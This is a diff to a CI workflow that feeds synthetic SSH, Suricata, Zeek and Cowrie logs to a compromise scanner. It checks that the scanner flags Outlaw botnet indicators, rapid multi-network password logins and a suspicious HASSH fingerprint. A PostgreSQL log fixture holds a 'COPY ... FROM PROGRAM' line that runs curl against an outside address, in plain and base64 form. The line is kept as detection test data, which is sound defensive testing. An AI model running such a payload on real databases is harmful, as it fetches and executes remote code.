@@ -403,6 +403,8 @@ env:
     eve.json shows 1 connections to 209.99.186.23, an address named in the public control list of the Outlaw botnet
     eve.json shows 1 connections to 209.99.187.3, an address named in the public control list of the Outlaw botnet
     eve.json shows 1 connections to 209.99.187.89, an address named in the public control list of the Outlaw botnet
+    LOOK  The account 'z***' signed in over SSH with its password from 3 different networks within 30 minutes (192.0.x.x, 198.51.x.x, 203.0.x.x)
+    eve.json shows the SSH client fingerprint (HASSH) acaa53e0a7d7ac7d1255103f37901306 from 1 public addresses that also signed in to this machine with a password (198.51.x.x)
     web requests for /arm5 or /arm7 on port 7768
     eve.json shows 1 messages that tell a device to mount a network folder from 72.56.52.9
   # The shell scanner only, both systems. An @ stands for the folder of PostgreSQL's logs.
@@ -441,6 +443,9 @@ env:
     /etc/.sysd.boot is the start script .sysd.boot of the KATARU bot's build of 2 January
     WARN  /etc/.sysd.boot exists
     WARN  /etc/cron.d/zz175 starts .sysd.boot
+    cowrie.json shows password sign-ins that worked from 1 public addresses with the SSH client fingerprint (HASSH) acaa53e0
+    ssh.log shows the SSH client fingerprint (HASSH) acaa53e0a7d7ac7d1255103f37901306 from 1 public addresses
+    LOOK  The account 'y***' signed in over SSH with its password from 4 different networks within 30 minutes
     /etc/hosts.deny is empty. The Outlaw botnet empties it
     A folder is mounted from 72.56.52.9: 72.56.52.9:/nfs on /mnt/zz175
     A folder was mounted here from 72.56.52.9
@@ -469,6 +474,8 @@ env:
     mounted here from 72.56.52.9
     network folder from 72.56.52.9
     calls itself rsync
+    signed in over SSH with its password from
+    acaa53e0
     .sysd.boot exists
     starts .sysd.boot
     build of 2 January
@@ -1413,9 +1420,28 @@ jobs:
           $wrap = Join-Path (Get-Location) "off175\run.ps1"
           function Wrap([string[]]$peers) { Set-Content $wrap @(
             "function Get-NetTCPConnection { param(`$State, `$RemotePort, `$LocalPort, `$RemoteAddress) if (`$State -or `$RemotePort) { return }; foreach (`$a in '$($peers -join "','")') { [pscustomobject]@{ State = 'Established'; LocalAddress = '192.0.2.9'; LocalPort = 50000; RemoteAddress = `$a; RemotePort = 443; OwningProcess = 4 } } }",
+            "function Get-WinEvent { param(`$FilterHashtable, `$MaxEvents) if (`$FilterHashtable.LogName -ne 'OpenSSH/Operational') { return }; foreach (`$l in Get-Content off175\ssh.txt) { `$t, `$m = `$l -split '\|', 2; [pscustomobject]@{ TimeCreated = [datetime]`$t; Message = `$m } } }",
             '. .\scanners\acidripp-scan.ps1 -Offline off175 -NoReport') }
+          # Sign-ins that are ordinary, as in the other job: two networks, three over hours, keys, inside the network, failures.
+          Set-Content off175\ssh.txt @(
+            '2027-01-02T09:00:00|sshd: Accepted password for zora175 from 198.51.100.83 port 40001 ssh2',
+            '2027-01-02T09:10:00|sshd: Accepted password for zora175 from 203.0.113.84 port 40001 ssh2',
+            '2027-01-02T09:41:00|sshd: Accepted password for zora175 from 192.0.2.85 port 40001 ssh2',
+            '2027-01-02T09:20:00|sshd: Accepted publickey for zkey175 from 198.51.100.81 port 40001 ssh2: ED25519 SHA256:standin',
+            '2027-01-02T09:21:00|sshd: Accepted publickey for zkey175 from 203.0.113.81 port 40001 ssh2: ED25519 SHA256:standin',
+            '2027-01-02T09:22:00|sshd: Accepted publickey for zkey175 from 192.0.2.81 port 40001 ssh2: ED25519 SHA256:standin',
+            '2027-01-02T09:20:00|sshd: Accepted password for zlan175 from 10.0.0.8 port 40001 ssh2',
+            '2027-01-02T09:21:00|sshd: Accepted password for zlan175 from 192.168.1.8 port 40001 ssh2',
+            '2027-01-02T09:22:00|sshd: Accepted password for zlan175 from 172.16.0.8 port 40001 ssh2',
+            '2027-01-02T09:20:00|sshd: Failed password for zbad175 from 198.51.100.82 port 40001 ssh2',
+            '2027-01-02T09:21:00|sshd: Failed password for zbad175 from 203.0.113.82 port 40001 ssh2',
+            '2027-01-02T09:22:00|sshd: Failed password for zbad175 from 192.0.2.82 port 40001 ssh2')
           Wrap "179.43.180.8", "202.155.10.15"
           Set-Content "$su\eve.json" @(
+            '{"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"ssh","src_ip":"198.51.100.81","dest_ip":"192.0.2.9","dest_port":22,"ssh":{"client":{"software_version":"OpenSSH_7.4","hassh":{"hash":"acaa53e0a7d7ac7d1255103f37901306"}},"server":{"software_version":"OpenSSH_9.2p1"}}}',
+            '{"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"ssh","src_ip":"198.51.100.82","dest_ip":"192.0.2.9","dest_port":22,"ssh":{"client":{"software_version":"OpenSSH_7.4","hassh":{"hash":"acaa53e0a7d7ac7d1255103f37901306"}},"server":{"software_version":"OpenSSH_9.2p1"}}}',
+            '{"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"ssh","src_ip":"10.0.0.8","dest_ip":"192.0.2.9","dest_port":22,"ssh":{"client":{"software_version":"OpenSSH_7.4","hassh":{"hash":"acaa53e0a7d7ac7d1255103f37901306"}},"server":{"software_version":"OpenSSH_9.2p1"}}}',
+            '{"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"ssh","src_ip":"198.51.100.83","dest_ip":"192.0.2.9","dest_port":22,"ssh":{"client":{"software_version":"OpenSSH_7.4","hassh":{"hash":"ec7378c1a92f5a8dde7e8b7a1ddf33d1"}},"server":{"software_version":"OpenSSH_9.2p1"}}}',
             '{"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.18","dest_port":443}',
             '{"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.21","dest_port":443}',
             '{"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.100.9","dest_port":443}',
@@ -1434,8 +1460,13 @@ jobs:
             $bad = @($quiet | Where-Object { $out -match [Regex]::Escape($_) })
             if ($bad.Count) { Write-Host "Found on ordinary traffic under ${ps}: $($bad -join ' | ')"; exit 1 }
           }
+          Add-Content off175\ssh.txt @(
+            '2027-01-02T11:29:00|sshd: Accepted password for zoe175 from 203.0.113.91 port 40001 ssh2',
+            '2027-01-02T11:00:00|sshd: Accepted password for zoe175 from 192.0.2.91 port 40001 ssh2',
+            '2027-01-02T11:15:00|sshd: Accepted password for zoe175 from 198.51.100.91 port 40001 ssh2')
           Wrap "179.43.180.86", "202.155.10.159"
           Add-Content "$su\eve.json" @(
+            '{"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"ssh","src_ip":"198.51.100.91","dest_ip":"192.0.2.9","dest_port":22,"ssh":{"client":{"software_version":"OpenSSH_7.4","hassh":{"hash":"acaa53e0a7d7ac7d1255103f37901306"}},"server":{"software_version":"OpenSSH_9.2p1"}}}',
             '{"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.188","dest_port":443}',
             '{"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.211","dest_port":443}',
             '{"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.100.97","dest_port":443}',
@@ -2551,7 +2582,38 @@ jobs:
           sudo mkdir -p "$Z" /var/log/suricata "$P" /etc/sudoers.d /etc/init.d /etc/systemd/system "$H/.ssh" "$O/.ssh" /etc/ssh
           # the steps before left their own findings; this one starts from its own logs
           sudo rm -f "$Z"/*.log "$P"/*.log /tmp/.x369_persist_* /var/log/audit/audit.log /opt/cowrie/var/log/cowrie/cowrie.json /var/log/squid/access.log /var/log/haproxy.log
+          sudo mkdir -p /opt/cowrie/var/log/cowrie; CO=/opt/cowrie/var/log/cowrie/cowrie.json; AU=/var/log/auth.log
           : > "$HOME/.bash_history"
+          # Sign-ins that are ordinary: one person moving between two networks, three networks over hours, keys, addresses inside
+          # the network, failures only. 198.51.100.81 has the fingerprint and a key, .82 the fingerprint and failures only.
+          sudo tee "$AU" >/dev/null <<'EOF'
+          Jan  2 09:00:00 gw sshd[11]: Accepted password for zora175 from 198.51.100.83 port 40001 ssh2
+          Jan  2 09:10:00 gw sshd[11]: Accepted password for zora175 from 203.0.113.84 port 40001 ssh2
+          Jan  2 09:12:00 gw sshd[11]: Accepted password for zora175 from 203.0.114.84 port 40001 ssh2
+          Jan  2 09:41:00 gw sshd[11]: Accepted password for zora175 from 192.0.2.85 port 40001 ssh2
+          Jan  2 09:20:00 gw sshd[11]: Accepted password for zack175 from 192.0.2.85 port 40001 ssh2
+          Jan  2 09:20:00 gw sshd[11]: Accepted publickey for zkey175 from 198.51.100.81 port 40001 ssh2: ED25519 SHA256:standin
+          Jan  2 09:21:00 gw sshd[11]: Accepted publickey for zkey175 from 203.0.113.81 port 40001 ssh2: ED25519 SHA256:standin
+          Jan  2 09:22:00 gw sshd[11]: Accepted publickey for zkey175 from 192.0.2.81 port 40001 ssh2: ED25519 SHA256:standin
+          Jan  2 09:20:00 gw sshd[11]: Accepted password for zlan175 from 10.0.0.8 port 40001 ssh2
+          Jan  2 09:21:00 gw sshd[11]: Accepted password for zlan175 from 192.168.1.8 port 40001 ssh2
+          Jan  2 09:22:00 gw sshd[11]: Accepted password for zlan175 from 172.16.0.8 port 40001 ssh2
+          Jan  2 09:23:00 gw sshd[11]: Accepted password for zlan175 from 100.64.0.8 port 40001 ssh2
+          Jan  2 09:20:00 gw sshd[11]: Failed password for zbad175 from 198.51.100.82 port 40001 ssh2
+          Jan  2 09:21:00 gw sshd[11]: Failed password for zbad175 from 203.0.113.82 port 40001 ssh2
+          Jan  2 09:22:00 gw sshd[11]: Failed password for zbad175 from 192.0.2.82 port 40001 ssh2
+          EOF
+          sudo tee "$CO" >/dev/null <<'EOF'
+          {"eventid":"cowrie.client.kex","hassh":"acaa53e0a7d7ac7d1255103f37901306","src_ip":"198.51.100.82","session":"b1"}
+          {"eventid":"cowrie.login.failed","username":"zbad175","password":"secret-175","src_ip":"198.51.100.82","session":"b1"}
+          {"eventid":"cowrie.client.kex","hassh":"ec7378c1a92f5a8dde7e8b7a1ddf33d1","src_ip":"198.51.100.83","session":"b2"}
+          {"eventid":"cowrie.login.success","username":"zora175","password":"secret-175","src_ip":"198.51.100.83","session":"b2"}
+          {"eventid":"cowrie.client.kex","hassh":"acaa53e0a7d7ac7d1255103f37901306","src_ip":"198.51.100.81","session":"b3"}
+          {"eventid":"cowrie.login.success","username":"zkey175","key":"AAAAstandin","type":"ssh-ed25519","src_ip":"198.51.100.81","session":"b3"}
+          {"eventid":"cowrie.client.kex","hassh":"acaa53e0a7d7ac7d1255103f37901306","src_ip":"10.0.0.8","session":"b4"}
+          {"eventid":"cowrie.login.success","username":"zlan175","password":"secret-175","src_ip":"10.0.0.8","session":"b4"}
+          EOF
+          printf '#fields\tts\tuid\tid.orig_h\tid.orig_p\tid.resp_h\tid.resp_p\tversion\tauth_success\tauth_attempts\tclient\thassh\n1798884000.0\tCa1\t198.51.100.81\t40001\t192.0.2.9\t22\t2\tT\t1\tSSH-2.0-OpenSSH_7.4\tacaa53e0a7d7ac7d1255103f37901306\n' | sudo tee "$Z/ssh.log" >/dev/null
           cat > "$T/sha256sum" <<'EOF'
           #!/bin/sh
           for f in "$@"; do
@@ -2579,6 +2641,10 @@ jobs:
           mounts "72.56.52.90:/nfs on /mnt/zz175 type nfs (rw,relatime)"
           peers 179.43.180.8 202.155.10.15
           sudo tee "$E" >/dev/null <<'EOF'
+          {"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"ssh","src_ip":"198.51.100.81","dest_ip":"192.0.2.9","dest_port":22,"ssh":{"client":{"software_version":"OpenSSH_7.4","hassh":{"hash":"acaa53e0a7d7ac7d1255103f37901306"}},"server":{"software_version":"OpenSSH_9.2p1"}}}
+          {"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"ssh","src_ip":"198.51.100.82","dest_ip":"192.0.2.9","dest_port":22,"ssh":{"client":{"software_version":"OpenSSH_7.4","hassh":{"hash":"acaa53e0a7d7ac7d1255103f37901306"}},"server":{"software_version":"OpenSSH_9.2p1"}}}
+          {"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"ssh","src_ip":"10.0.0.8","dest_ip":"192.0.2.9","dest_port":22,"ssh":{"client":{"software_version":"OpenSSH_7.4","hassh":{"hash":"acaa53e0a7d7ac7d1255103f37901306"}},"server":{"software_version":"OpenSSH_9.2p1"}}}
+          {"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"ssh","src_ip":"198.51.100.83","dest_ip":"192.0.2.9","dest_port":22,"ssh":{"client":{"software_version":"OpenSSH_7.4","hassh":{"hash":"ec7378c1a92f5a8dde7e8b7a1ddf33d1"}},"server":{"software_version":"OpenSSH_9.2p1"}}}
           {"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.18","dest_port":443}
           {"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.21","dest_port":443}
           {"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.100.9","dest_port":443}
@@ -2626,6 +2692,7 @@ jobs:
             true
           done
           sudo tee -a "$E" >/dev/null <<'EOF'
+          {"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"ssh","src_ip":"198.51.100.91","dest_ip":"192.0.2.9","dest_port":22,"ssh":{"client":{"software_version":"OpenSSH_7.4","hassh":{"hash":"acaa53e0a7d7ac7d1255103f37901306"}},"server":{"software_version":"OpenSSH_9.2p1"}}}
           {"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.188","dest_port":443}
           {"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.211","dest_port":443}
           {"timestamp":"2027-01-02T10:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.100.97","dest_port":443}
@@ -2658,6 +2725,21 @@ jobs:
           printf '1798884000.0\tCaaaa8\t192.0.2.9\t51003\t198.51.100.9\t7768\t1\tGET\t198.51.100.9\t/arm5\t-\t1.0\t-\t-\t0\t10\t200\n1798884000.0\tCaaaa9\t192.0.2.9\t51004\t198.51.100.9\t7768\t1\tGET\t198.51.100.9\t/arm7?t=telnet\t-\t1.0\t-\t-\t0\t10\t200\n' | sudo tee -a "$Z/http.log" >/dev/null
           mounts "72.56.52.9:/nfs on /mnt/zz175 type nfs (ro,relatime)"
           peers 179.43.180.86 202.155.10.159
+          # One login from three networks in 29 minutes, out of order; another over New Year's Eve, in the other form of time.
+          sudo tee -a "$AU" >/dev/null <<'EOF'
+          Jan  2 11:29:00 gw sshd[11]: Accepted password for zoe175 from 203.0.113.91 port 40001 ssh2
+          Jan  2 11:00:00 gw sshd-session[11]: Accepted password for zoe175 from 192.0.2.91 port 40001 ssh2
+          Jan  2 11:15:00 gw sshd[11]: Accepted password for zoe175 from 198.51.100.91 port 40001 ssh2
+          2026-12-31T23:50:00.000001+00:00 gw sshd[11]: Accepted password for yan175 from 192.0.2.91 port 40001 ssh2
+          2026-12-31T23:55:00.000001+00:00 gw sshd[11]: Accepted password for yan175 from 198.51.100.92 port 40001 ssh2
+          2027-01-01T00:05:00.000001+00:00 gw sshd[11]: Accepted password for yan175 from 203.0.113.91 port 40001 ssh2
+          2027-01-01T00:06:00.000001+00:00 gw sshd[11]: Accepted password for yan175 from 198.18.0.91 port 40001 ssh2
+          EOF
+          sudo tee -a "$CO" >/dev/null <<'EOF'
+          {"eventid":"cowrie.client.kex","hassh":"acaa53e0a7d7ac7d1255103f37901306","src_ip":"198.51.100.91","session":"b5"}
+          {"eventid":"cowrie.login.success","username":"zoe175","password":"secret-175","src_ip":"198.51.100.91","session":"b5"}
+          EOF
+          printf '1798884000.0\tCa2\t198.51.100.91\t40001\t192.0.2.9\t22\t2\tT\t1\tSSH-2.0-OpenSSH_7.4\tacaa53e0a7d7ac7d1255103f37901306\n' | sudo tee -a "$Z/ssh.log" >/dev/null
           # The address plain, and as base64 gives it; then another command in base64 (it reads: echo stand-in).
           B="$(printf 'true\ncurl http://175.119.7.220:81/js/curl.txt\n' | base64 | tr -d '\n')"
           printf '%s\n' "2027-01-02 10:00:00.330 UTC [4242] app@app LOG:  statement: COPY t FROM PROGRAM 'curl http://175.119.7.220:81/js/curl.txt' -- secret-175" \
@@ -2687,7 +2769,7 @@ jobs:
           check() {
             printf '%s\n' "$need" | sed "s|  @|  $P/|" | while IFS= read -r n; do [ -n "$n" ] || continue; printf '%s' "$1" | grep -q -F -- "$n" || { echo "Missing ($2): $n"; exit 1; }; done
             # an address of the control list alone is never more than worth a look; no command may reach the report
-            if printf '%s' "$1" | grep -E 'WARN .*public control list|secret-175|ZWNobyBz'; then echo "Too much is said ($2)"; exit 1; fi
+            if printf '%s' "$1" | grep -E 'WARN .*public control list|secret-175|ZWNobyBz|The account .*(zoe|yan)175'; then echo "Too much is said ($2)"; exit 1; fi
           }
           out="$(sudo env PATH="$T:$PATH" sh scanners/acidripp-scan.sh --offline off175 --no-report)"
           printf '%s\n' "$out" | grep -E "Outlaw|COPY|arm7|72.56.52.9|stand-in of ours|user number" || true
